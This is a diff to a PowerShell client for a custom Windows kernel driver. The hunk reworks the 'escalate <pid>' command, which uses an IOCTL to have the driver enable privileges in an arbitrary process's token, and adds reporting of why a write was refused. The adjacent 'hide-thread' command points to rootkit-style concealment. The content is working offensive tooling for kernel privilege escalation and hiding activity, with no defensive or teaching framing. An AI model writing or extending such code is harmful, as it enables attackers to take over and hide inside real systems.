@@ -5958,10 +5958,32 @@ try {
             if ($null -eq $Arg1) { throw 'escalate: usage: escalate <pid>' }
             $req = New-ProcReq 13 ([uint32]::Parse($Arg1)) 0 0 0
             $out = Invoke-YghvIoctl -Code ([YghvCtlNative]::IoCtl(0x838)) -InBytes $req -OutputLength 4096
-            if ([BitConverter]::ToUInt64($out, 0) -eq 1) {
-                Write-Output ('escalate: pid={0} privileges enabled={1} total={2}' -f $Arg1, [BitConverter]::ToUInt64($out, 8), [BitConverter]::ToUInt64($out, 16))
+            #
+            # 9.729: q3 IS THE REASON, AND WITHOUT IT 'enabled=0 total=0' SAYS NOTHING.
+            #
+            # The rewrite refuses instead of guessing (see yghv_proc.c: the offsets
+            # are no longer hard-coded, the candidate block is validated against the
+            # privilege-bitmap invariants, and a failure writes nothing). A refusal
+            # therefore arrives as ok=1 with enabled=0 -- which on its own is
+            # indistinguishable from 'the token had no privileges'. q3 separates the
+            # two: 0 = ok, 1 = no privileges block found in the scanned range,
+            # 2 = the block found does not satisfy the invariants or did not read back.
+            # Printing it is the difference between a measurement and a shrug.
+            $escOk = [BitConverter]::ToUInt64($out, 0)
+            $escEnabled = [BitConverter]::ToUInt64($out, 8)
+            $escTotal = [BitConverter]::ToUInt64($out, 16)
+            $escWhy = [BitConverter]::ToUInt64($out, 24)
+            if ($escOk -eq 1 -and $escWhy -eq 0) {
+                Write-Output ('escalate: pid={0} privileges enabled={1} total={2}' -f $Arg1, $escEnabled, $escTotal)
+            } elseif ($escOk -eq 1) {
+                $whyText = switch ($escWhy) {
+                    1 { 'no privileges block found in the scanned TOKEN range' }
+                    2 { 'the candidate block failed the bitmap invariants, or the store did not read back' }
+                    default { ('reason ' + $escWhy) }
+                }
+                Write-Output ('escalate: pid={0} REFUSED: {1} (total seen={2}) -- nothing was written' -f $Arg1, $whyText, $escTotal)
             } else {
-                throw ('escalate failed: code={0}' -f [BitConverter]::ToUInt64($out, 8))
+                throw ('escalate failed: code={0}' -f $escEnabled)
             }
         }
         'hide-thread' {
